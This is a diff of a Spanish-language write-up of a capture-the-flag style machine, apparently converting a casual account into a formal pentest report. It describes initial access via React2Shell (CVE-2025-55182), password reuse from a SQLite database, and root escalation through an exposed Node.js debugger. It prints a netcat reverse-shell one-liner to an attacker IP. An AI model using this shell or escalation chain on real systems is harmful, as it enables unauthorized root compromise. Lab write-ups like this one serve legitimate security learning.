@@ -1,47 +1,36 @@
-* Dificultad: EasyPeasy
-**Vulnerabilidad: React2Shell (CVE-2025-55182)**
-[Más información](https://github.com/ejpir/CVE-2025-55182-research)
-La esencia de esta vulnerabilidad radica en una **deserialización insegura de datos** en el backend de React. Yo como atacante puedo enviar una petición HTTP con un payload y el servidor, al no aplicar una validación segura, lo ejecutará.
+**Dificultad**: Easy
 
-Ahora, jaja, para saber el payload, hay que meterse de lleno en este framework. Aún soy script-kiddie jaja.
+**Vulnerabilidad**:
+* React2Shell (CVE-2025-55182)
+Vulnerabilidad de deserialización insegura en el backend de React que permite la ejecución remota de código al procesar peticiones HTTP con payloads maliciosos sin validación adecuada.
 
-- **React (Versiones 19.0, 19.1.0, 19.1.1 y 19.2.0)**:
-    - `react-server-dom-webpack`
-    - `react-server-dom-turbopack`
-    - `react-server-dom-parcel`
-- **Next.js**:
-    - Todas las ramas **15.x** y **16.x** previas a los parches de seguridad.
-    - Versiones desde la `14.3.0-canary.77` en adelante.
+**Versiones afectadas**:
 
-**Fases del Pentest:**
+* React (19.0, 19.1.0, 19.1.1 y 19.2.0): react-server-dom-webpack, react-server-dom-turbopack, react-server-dom-parcel.
 
-1. **Intrusión**
-La instrusión se dió mediante React2Shell, ya que la aplicación web corre con Next.js 15.0.3, vulnerable a este CVE.
-Mediante esta vulnerabilidad se pudo conseguir una shell con el usuario "www-data". A partir de aquí realicé la enumeración en busca de información de la máquina y ciertos vectores de ataque.
+* Next.js: Todas las ramas 15.x y 16.x previas a los parches de seguridad, así como versiones desde 14.3.0-canary.77 en adelante.
 
-Hallazgos:
-* Existen dos usuarios con shell: root y engineer
-* En el directorio /opt/reactor-app/ encontré el archivo `reactor.db`.
+**Fases del pentest**:
 
-2. **Movimiento lateral**
-Con la base de datos expuesta (`reactor.db`), encontré las credenciales del usuario "engineer". Simplemente, coincidió, al parecer es común que la misma contraseña utilizada para el sistema operativo, se utilice para servicios y aplicaciones. Con esto pasé de ser el usuario "www-data" a ser "engineer" mediante **ssh**. 
+1. Intrusión
+La aplicación web ejecutaba Next.js 15.0.3, vulnerable a CVE-2025-55182 (React2Shell). Mediante su explotación se obtuvo una shell inicial como el usuario www-data. Durante la enumeración del sistema se identificaron dos usuarios con shell (root y engineer) y el archivo de base de datos /opt/reactor-app/reactor.db.
 
-3. **Escalada de Privilegios**
-La escalada de privilegios se llevó a cabo al descubrir un servicio interno en `localhost:9229`, el cual ejecutaba:
+2. Movimiento lateral
+Al inspeccionar la base de datos expuesta (reactor.db), se extrajeron las credenciales del usuario engineer. Debido a la reutilización de contraseñas entre la aplicación y el sistema operativo, fue posible autenticarse vía SSH como engineer.
 
-`root /usr/bin/node --inspect=127.0.0.1:9229 /opt/uptime-monitor/worker.js`
+3. Escalada de Privilegios
+Durante la enumeración interna se detectó un servicio de Node.js escuchando localmente en 127.0.0.1:9229 con el modo de depuración habilitado bajo el usuario root:
+Bash
 
-Se obersva que en este endpoint se está ejecutando un servicio de node.js con la flag --inspect, la cual permite debuguear una aplicación. Dado que root es quién está ejecutando esto, si de alguna manera, alguien (ajaja) lograse inyectar código dentro del entorno de ejecución, enotnces chim-pum. 
+root /usr/bin/node --inspect=127.0.0.1:9229 /opt/uptime-monitor/worker.js
 
-Y bueno, esto fue increíble porque fue la primera vez que debugué una aplicación remotamente jaja.
-Entonces realicé port forwarding por ssh. Con esto me conecté mediante `node inspect <ip>:<port>` y así pude acceder al espacio de ejecución.
+Para interactuar con el depurador expuesto únicamente en localhost, se configuró un túnel mediante SSH Local Port Forwarding y se estableció conexión utilizando node inspect <ip>:<puerto>.
 
-En el entorno de depuración, ejecuté lo siguiente:
+Dentro del entorno de depuración (repl), se ejecutó el siguiente código para invocar una reverse shell con privilegios de root:
 
-```
+```javascript
 repl
 require = process.mainModule.require
 require('child_process').execSync('rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.164 4444 >/tmp/f')
 ```
- 
- Y finalmente, obtuve la shell como root. Fue increíble.
+Con esto se obtuvo acceso completo al sistema como root.
